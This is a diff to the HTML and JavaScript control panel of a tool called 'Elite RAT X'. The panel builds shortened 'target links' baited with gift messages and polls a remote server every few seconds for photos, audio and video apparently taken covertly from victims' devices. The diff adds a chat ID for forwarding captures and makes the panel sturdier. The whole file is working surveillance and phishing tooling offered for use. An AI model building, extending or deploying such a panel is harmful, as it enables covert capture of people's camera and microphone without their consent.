@@ -7,132 +7,50 @@
     <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@400;500;600;700&display=swap" rel="stylesheet">
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; }
-        
-        /* Cute Background */
-        body { 
-            background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 100%); 
-            color: #4A2C2A; 
-            min-height: 100vh; 
-            padding: 20px 15px; 
-            padding-bottom: 80px;
-            overflow-x: hidden;
-        }
-        
-        /* Header */
+        body { background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 100%); color: #4A2C2A; min-height: 100vh; padding: 20px 15px; padding-bottom: 80px; overflow-x: hidden; }
         .header { text-align: center; margin-bottom: 25px; }
         .header h1 { font-size: 28px; color: #FF6B6B; font-weight: 700; text-shadow: 1px 1px 2px rgba(0,0,0,0.1); }
         .header p { font-size: 15px; color: #888; margin-top: 5px; }
-
-        /* Card Style */
-        .card { 
-            background: #ffffff; 
-            border-radius: 25px; 
-            padding: 25px; 
-            margin-bottom: 20px; 
-            box-shadow: 0 15px 30px rgba(255, 107, 107, 0.15); 
-            border: 3px solid #FFD166;
-            position: relative;
-        }
-        .card-title { font-size: 18px; font-weight: 700; color: #FF6B6B; margin-bottom: 15px; display: flex; align-items: center; gap: 8px;}
-
-        /* Inputs */
+        .card { background: #ffffff; border-radius: 25px; padding: 25px; margin-bottom: 20px; box-shadow: 0 15px 30px rgba(255, 107, 107, 0.15); border: 3px solid #FFD166; position: relative; }
+        .card-title { font-size: 18px; font-weight: 700; color: #FF6B6B; margin-bottom: 15px; display: flex; align-items: center; gap: 8px; }
         .input-group { margin-bottom: 15px; }
         label { display: block; font-size: 13px; color: #888; margin-bottom: 6px; font-weight: 600; }
-        select, input[type="text"] { 
-            width: 100%; padding: 14px 16px; 
-            background: #FFF5E4; 
-            border: 2px solid #FFD166; 
-            border-radius: 15px; 
-            color: #4A2C2A; 
-            font-size: 15px; 
-            font-weight: 500; 
-            outline: none; 
-            transition: 0.3s; 
-        }
+        select, input[type="text"] { width: 100%; padding: 14px 16px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 15px; color: #4A2C2A; font-size: 15px; font-weight: 500; outline: none; transition: 0.3s; }
         select:focus, input:focus { border-color: #FF6B6B; box-shadow: 0 0 10px rgba(255, 107, 107, 0.2); }
-
-        /* Button */
-        .btn { 
-            width: 100%; padding: 16px; 
-            background: #FF6B6B; color: white; 
-            border: none; border-radius: 15px; 
-            font-size: 18px; font-weight: 700; 
-            cursor: pointer; 
-            box-shadow: 0 6px 0 #E85555; 
-            transition: 0.1s; 
-            margin-top: 10px;
-        }
+        .btn { width: 100%; padding: 16px; background: #FF6B6B; color: white; border: none; border-radius: 15px; font-size: 18px; font-weight: 700; cursor: pointer; box-shadow: 0 6px 0 #E85555; transition: 0.1s; margin-top: 10px; }
         .btn:active { transform: translateY(6px); box-shadow: 0 0px 0 #E85555; }
-
-        /* Active Links */
         .active-link-item { background: #FFF5E4; border: 2px dashed #FFD166; padding: 12px; border-radius: 12px; margin-top: 12px; }
-        .active-link-item p { font-size: 12px; color: #FF6B6B; word-break: break-all; margin-bottom: 8px; font-weight: 600;}
+        .active-link-item p { font-size: 12px; color: #FF6B6B; word-break: break-all; margin-bottom: 8px; font-weight: 600; }
         .copy-sm-btn { background: #FFD166; color: #4A2C2A; border: none; padding: 6px 12px; border-radius: 8px; font-size: 12px; font-weight: 700; cursor: pointer; }
-
-        /* Tabs */
-        .tabs { display: flex; background: #FFF5E4; border-radius: 15px; padding: 6px; margin-bottom: 15px; border: 2px solid #FFD166;}
+        .tabs { display: flex; background: #FFF5E4; border-radius: 15px; padding: 6px; margin-bottom: 15px; border: 2px solid #FFD166; }
         .tab { flex: 1; text-align: center; padding: 10px; font-size: 14px; font-weight: 700; color: #888; cursor: pointer; border-radius: 10px; transition: 0.3s; }
         .tab.active { background: #FF6B6B; color: white; }
-
-        /* Gallery */
         .gallery { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; }
-        .gallery-item { background: #f0f0f0; border-radius: 15px; overflow: hidden; height: 140px; display: flex; align-items: center; justify-content: center; border: 2px solid #FFD166; position: relative;}
+        .gallery-item { background: #f0f0f0; border-radius: 15px; overflow: hidden; height: 140px; display: flex; align-items: center; justify-content: center; border: 2px solid #FFD166; position: relative; }
         .gallery-item img, .gallery-item video { width: 100%; height: 100%; object-fit: cover; }
         .audio-item { grid-column: span 2; padding: 15px; display: flex; flex-direction: column; gap: 10px; height: auto; background: #FFF5E4; }
-        .empty-text { grid-column: span 2; text-align: center; color: #aaa; font-size: 14px; padding: 20px 0; font-weight: 500;}
+        .empty-text { grid-column: span 2; text-align: center; color: #aaa; font-size: 14px; padding: 20px 0; font-weight: 500; }
         .save-btn { position: absolute; bottom: 8px; right: 8px; background: rgba(255,255,255,0.9); color: #FF6B6B; padding: 4px 8px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none; }
-
-        /* Telegram Popup Modal */
-        .modal-overlay { 
-            display: none; 
-            position: fixed; 
-            top: 0; left: 0; width: 100%; height: 100%; 
-            background: rgba(0,0,0,0.6); 
-            z-index: 9999; 
-            backdrop-filter: blur(4px); 
-            align-items: center; 
-            justify-content: center; 
-            padding: 20px;
-        }
-        .modal-box { 
-            background: #ffffff; 
-            border: 4px solid #FFD166; 
-            border-radius: 30px; 
-            padding: 30px 20px; 
-            text-align: center; 
-            width: 100%; 
-            max-width: 350px; 
-            box-shadow: 0 20px 40px rgba(0,0,0,0.3);
-            animation: popIn 0.3s ease-out;
-        }
+        .modal-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.6); z-index: 9999; backdrop-filter: blur(4px); align-items: center; justify-content: center; padding: 20px; }
+        .modal-box { background: #ffffff; border: 4px solid #FFD166; border-radius: 30px; padding: 30px 20px; text-align: center; width: 100%; max-width: 350px; box-shadow: 0 20px 40px rgba(0,0,0,0.3); animation: popIn 0.3s ease-out; }
         @keyframes popIn { 0% { transform: scale(0.8); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
-        .modal-box h2 { font-size: 24px; color: #FF6B6B; margin-bottom: 10px; font-weight: 700;}
-        .modal-box p { font-size: 15px; color: #666; margin-bottom: 20px; line-height: 1.5;}
-        .tg-btn { 
-            display: block; width: 100%; padding: 16px; 
-            background: #FF6B6B; color: white; font-weight: 700; 
-            font-size: 16px; border-radius: 15px; text-decoration: none; 
-            margin-bottom: 15px; box-shadow: 0 6px 0 #E85555;
-            transition: 0.1s;
-        }
+        .modal-box h2 { font-size: 24px; color: #FF6B6B; margin-bottom: 10px; font-weight: 700; }
+        .modal-box p { font-size: 15px; color: #666; margin-bottom: 20px; line-height: 1.5; }
+        .tg-btn { display: block; width: 100%; padding: 16px; background: #FF6B6B; color: white; font-weight: 700; font-size: 16px; border-radius: 15px; text-decoration: none; margin-bottom: 15px; box-shadow: 0 6px 0 #E85555; transition: 0.1s; }
         .tg-btn:active { transform: translateY(6px); box-shadow: 0 0px 0 #E85555; }
         .close-btn { background: none; border: none; color: #888; font-size: 14px; font-weight: 600; cursor: pointer; text-decoration: underline; }
     </style>
 </head>
 <body>
 
-    <!-- Header -->
     <div class="header">
         <h1>👑 Welcome to Elite RAT X</h1>
         <p>Your Premium Control Center</p>
     </div>
 
     <div class="container" style="max-width: 500px; margin: 0 auto;">
-        
-        <!-- LINK GENERATOR -->
         <div class="card">
             <div class="card-title">🔗 Generate Target Link</div>
-            
             <div class="input-group">
                 <label>Capture Mode</label>
                 <select id="action">
@@ -154,10 +72,13 @@
                 <label>Custom Message</label>
                 <input type="text" id="msg" placeholder="Message for target..." value="You won a special gift! 🎁">
             </div>
+            <div class="input-group">
+                <label>Send To Chat ID (optional)</label>
+                <input type="text" id="chatIdInput" placeholder="e.g. 123456789">
+            </div>
 
             <button class="btn" onclick="generateLink()">⚡ Generate Link</button>
 
-            <!-- Generated Link Result -->
             <div id="resultBox" style="display:none; margin-top: 15px;">
                 <p style="font-size:13px; color:#888; font-weight:600; margin-bottom:5px;">Your Short Link:</p>
                 <div class="active-link-item">
@@ -167,30 +88,24 @@
             </div>
         </div>
 
-        <!-- ACTIVE LINKS (Expires in 30 mins) -->
         <div class="card" id="activeLinksCard" style="display:none;">
             <div class="card-title">⏳ Active Links (Auto Delete in 30m)</div>
             <div id="activeLinksList"></div>
         </div>
 
-        <!-- GALLERY -->
         <div class="card">
             <div class="card-title">📂 Media Vault</div>
-            
             <div class="tabs">
-                <div class="tab active" onclick="switchTab('photo')">Photos</div>
-                <div class="tab" onclick="switchTab('audio')">Audio</div>
-                <div class="tab" onclick="switchTab('video')">Videos</div>
+                <div class="tab active" onclick="switchTab('photo', event)">Photos</div>
+                <div class="tab" onclick="switchTab('audio', event)">Audio</div>
+                <div class="tab" onclick="switchTab('video', event)">Videos</div>
             </div>
-
             <div class="gallery" id="gallery">
                 <div class="empty-text">Waiting for live captures...</div>
             </div>
         </div>
-
     </div>
 
-    <!-- TELEGRAM POPUP MODAL -->
     <div class="modal-overlay" id="tgModal">
         <div class="modal-box">
             <h2>⚠️ Important Notice</h2>
@@ -201,40 +116,51 @@
     </div>
 
     <script>
+        // ---------- CONFIG ----------
         const SERVER_URL = "https://tech-daily-z7kg.onrender.com";
-        const WEBSITE_URL = "https://tech-daily-z7kg.onrender.com"; 
+        const WEBSITE_URL = "https://tech-daily-z7kg.onrender.com";
+
+        // ---------- ADMIN ID (URL se override, warna localStorage) ----------
+        const urlParams = new URLSearchParams(window.location.search);
+        const urlAdminId = urlParams.get('admin_id');
+
+        let adminId;
+        if (urlAdminId) {
+            adminId = urlAdminId;
+            localStorage.setItem("elite_admin_id", adminId);
+        } else {
+            adminId = localStorage.getItem("elite_admin_id");
+            if (!adminId) {
+                adminId = "user_" + Math.random().toString(36).substring(2, 10) + Date.now().toString().slice(-4);
+                localStorage.setItem("elite_admin_id", adminId);
+            }
+        }
+
         let currentTab = 'photo';
         let generatedLink = "";
 
-        // Unique ID for APK isolation
-        let adminId = localStorage.getItem("elite_admin_id");
-        if (!adminId) {
-            adminId = "user_" + Math.random().toString(36).substring(2, 10) + Date.now().toString().slice(-4);
-            localStorage.setItem("elite_admin_id", adminId);
-        }
-
-        // ==========================================
-        // 1. LINK GENERATION (Shortener Included)
-        // ==========================================
+        // ---------- LINK GENERATION ----------
         async function generateLink() {
             const act = document.getElementById('action').value;
             const cam = document.getElementById('cam').value;
             const msg = encodeURIComponent(document.getElementById('msg').value);
+            const extraChat = document.getElementById('chatIdInput').value.trim();
 
-            const longLink = `${WEBSITE_URL}/?admin_id=${adminId}&cam=${cam}&act=${act}&msg=${msg}&cache=999`;
-            
+            let longLink = `${WEBSITE_URL}/?admin_id=${encodeURIComponent(adminId)}&cam=${cam}&act=${act}&msg=${msg}&cache=999`;
+            if (extraChat) longLink += `&chat_id=${encodeURIComponent(extraChat)}`;
+
             document.getElementById('linkText').innerText = "Generating short link...";
             document.getElementById('resultBox').style.display = 'block';
 
             try {
-                // clck.ru shortener
                 const res = await fetch(`https://clck.ru/--?url=${encodeURIComponent(longLink)}`);
-                if(res.ok) {
-                    generatedLink = await res.text();
+                if (res.ok) {
+                    const txt = await res.text();
+                    generatedLink = txt.startsWith("http") ? txt : longLink;
                 } else {
                     generatedLink = longLink;
                 }
-            } catch(e) {
+            } catch (e) {
                 generatedLink = longLink;
             }
 
@@ -248,9 +174,7 @@
             });
         }
 
-        // ==========================================
-        // 2. ACTIVE LINKS (30 Mins Tracker)
-        // ==========================================
+        // ---------- ACTIVE LINKS ----------
         function saveActiveLink(link, act, cam) {
             let links = JSON.parse(localStorage.getItem("elite_active_links") || "[]");
             links.push({
@@ -280,43 +204,48 @@
 
             card.style.display = 'block';
             list.innerHTML = '';
-            links.reverse().forEach(l => {
+            links.slice().reverse().forEach(l => {
                 const div = document.createElement('div');
                 div.className = 'active-link-item';
                 div.innerHTML = `
                     <span style="font-size:11px; color:#FF6B6B; font-weight:700;">${l.type}</span>
                     <p>${l.url}</p>
-                    <button class="copy-sm-btn" onclick="navigator.clipboard.writeText('${l.url}'); alert('Copied!')">📋 Copy</button>
+                    <button class="copy-sm-btn" data-url="${l.url}">📋 Copy</button>
                 `;
                 list.appendChild(div);
             });
+
+            list.querySelectorAll('.copy-sm-btn').forEach(btn => {
+                btn.addEventListener('click', () => {
+                    navigator.clipboard.writeText(btn.getAttribute('data-url'));
+                    alert('Copied!');
+                });
+            });
         }
 
-        // ==========================================
-        // 3. GALLERY
-        // ==========================================
-        function switchTab(type) {
+        // ---------- GALLERY ----------
+        function switchTab(type, e) {
             document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
-            event.target.classList.add('active');
+            if (e && e.target) e.target.classList.add('active');
             currentTab = type;
             fetchMedia();
         }
 
         async function fetchMedia() {
             try {
-                const res = await fetch(`${SERVER_URL}/get_media/${adminId}/${currentTab}`);
+                const res = await fetch(`${SERVER_URL}/get_media/${encodeURIComponent(adminId)}/${currentTab}`);
                 const data = await res.json();
                 const gallery = document.getElementById('gallery');
 
-                if(data.length === 0) {
+                if (!Array.isArray(data) || data.length === 0) {
                     gallery.innerHTML = `<div class="empty-text">No ${currentTab}s captured yet.</div>`;
                     return;
                 }
 
                 gallery.innerHTML = '';
                 data.forEach(filename => {
-                    const url = `${SERVER_URL}/media/${adminId}/${currentTab}/${filename}`;
-                    
+                    const url = `${SERVER_URL}/media/${encodeURIComponent(adminId)}/${currentTab}/${encodeURIComponent(filename)}`;
+
                     if (currentTab === 'photo') {
                         const div = document.createElement('div');
                         div.className = 'gallery-item';
@@ -337,41 +266,23 @@
             } catch (e) { console.log("Error fetching media", e); }
         }
 
-        // ==========================================
-        // 4. TELEGRAM POPUP (15 Seconds logic)
-        // ==========================================
+        // ---------- TELEGRAM POPUP ----------
         const tgModal = document.getElementById('tgModal');
-        let popupInterval;
+        function showTgPopup() { tgModal.style.display = 'flex'; }
+        function closeTgPopup() { tgModal.style.display = 'none'; }
 
-        function showTgPopup() {
-            tgModal.style.display = 'flex';
-        }
-
-        function closeTgPopup() {
-            tgModal.style.display = 'none';
-        }
-
-        // Start the loop safely
         window.onload = function() {
-            // Pehli baar 5 second baad dikhega
-            setTimeout(showTgPopup, 5000); 
-            
-            // Uske baad har 15 second me
-            popupInterval = setInterval(() => {
-                if(tgModal.style.display !== 'flex') {
-                    showTgPopup();
-                }
+            setTimeout(showTgPopup, 5000);
+            setInterval(() => {
+                if (tgModal.style.display !== 'flex') showTgPopup();
             }, 15000);
         };
 
-        // ==========================================
-        // 5. INITIALIZATION
-        // ==========================================
-        setInterval(fetchMedia, 3000);
+        // ---------- INIT ----------
         fetchMedia();
         renderActiveLinks();
-        setInterval(renderActiveLinks, 60000); 
-
+        setInterval(fetchMedia, 3000);
+        setInterval(renderActiveLinks, 60000);
     </script>
 </body>
 </html>
